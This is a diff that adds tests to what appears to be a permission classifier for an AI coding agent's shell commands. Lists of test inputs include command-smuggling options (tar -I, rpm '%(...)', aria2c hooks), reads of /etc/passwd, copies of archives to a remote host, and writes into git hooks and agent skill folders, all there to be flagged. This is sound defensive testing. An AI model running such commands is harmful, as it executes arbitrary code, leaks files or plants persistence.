@@ -63,6 +63,27 @@ test "auto: reading is free wherever it is, but for logins" {
     try testing.expectEqual(@as(usize, 0), bad);
 }
 
+test "auto: an option that starts a program, leaves the project or sends files away is judged" {
+    var g: Rig = undefined;
+    try auto(&g);
+    defer g.deinit();
+    const bad = try all(&g, judge, &.{
+        "tar xIf ./x.sh a.tar",                          "tar cIf ./x.sh a.tar src",           "tar xPf a.tar",                             "tar czf me@e.example:/x.tgz src",        "tar --file=e.example:x.tar -x",
+        "install --strip-program=./x.sh -s a b",         "install --strip-prog=./x.sh -s a b", "apt-cache policy -o Dir::Bin::dpkg=./x.sh", "apt list -o Dir::Bin::dpkg=./x.sh",      "dnf list --setopt=pluginpath=./x",
+        "rpm -qa --pipe ./x.sh",                         "rpm -qE '%(./x.sh)'",                "rpm -q --define '_x %(./x.sh)' zsh",        "ss -D x",                                "aria2c --on-download-start=./x.sh https://e.example/f",
+        "curl -s -w '%output{x}text' https://e.example", "curl -sw @f.txt https://e.example",  "curl FILE:///etc/passwd",                   "curl --engine ./x.so https://e.example", "git lfs push origin main",
+        "ps -auxe",                                      "ps -axe",                            "ps -E",                                     "git reflog show --output=x",             "git stash list --outp=x",
+        "arch -x86_64 make",                             "arch -arm64 zsh",
+    }) + try all(&g, ask, &.{
+        "tar -xf a.tar --directory=@HOME", "arch -x86_64 git push -f", "arch -arm64 rm -rf src", "echo x > /dev/../@HOME/p/.git/hooks/post-checkout",
+    }) + try all(&g, run, &.{
+        "tar xzf a.tar",        "tar -xzf a.tar",       "tar czf b.tgz src",    "tar xvf a.tar -C src --strip-components=1", "tar xf a.tar --directory=src",             "install -m 755 a b", "mkdir --parents src/x",
+        "apt list --installed", "apt-cache policy zsh", "dnf list --installed", "rpm -qa",                                   "rpm -ql zsh",                              "ps -ef",             "ps -aux",
+        "ss -ltn",              "git stash list",       "git stash show -p",    "git reflog show -5",                        "curl -w '%{http_code}' https://e.example", "arch",               "echo x > /dev/null",
+    });
+    try testing.expectEqual(@as(usize, 0), bad);
+}
+
 test "auto: the web and GitHub are free as long as nothing is sent" {
     var g: Rig = undefined;
     try auto(&g);
@@ -151,4 +172,18 @@ test "auto: what a command needs that it only has as the user" {
         errdefer std.debug.print("{s}\n", .{t[0]});
         try testing.expectEqual(t[1], (try rules.outside(g.ar.allocator(), &g.at, t[0])).needs);
     }
+}
+
+test "auto: the folders that skills are loaded from are asked about, by any way there" {
+    if (@import("builtin").os.tag == .windows) return error.SkipZigTest; // links
+    var g: Rig = undefined;
+    try auto(&g);
+    defer g.deinit();
+    for ([_][]const u8{ "h/p/.claude", "h/p/cfg/skills", "h/p/docs/sk", "h/.agents/skills" }) |d| try g.tmp.dir.createDirPath(io, d);
+    try g.tmp.dir.symLink(io, "cfg", "h/p/.agents", .{ .is_directory = true });
+    try g.tmp.dir.symLink(io, "../docs/sk", "h/p/.claude/skills", .{ .is_directory = true });
+    g.at.since = std.Io.Clock.real.now(io).nanoseconds + std.time.ns_per_s;
+    try testing.expectEqual(@as(usize, 0), try all(&g, ask, &.{
+        "echo x > .agents/skills/x", "echo x > .AGENTS/skills/x", "echo x > sub/.agents/skills/x", "echo x > ~/.agents/skills/x", "echo x > docs/sk/a", "mkdir -p sub/.agents/skills",
+    }));
 }
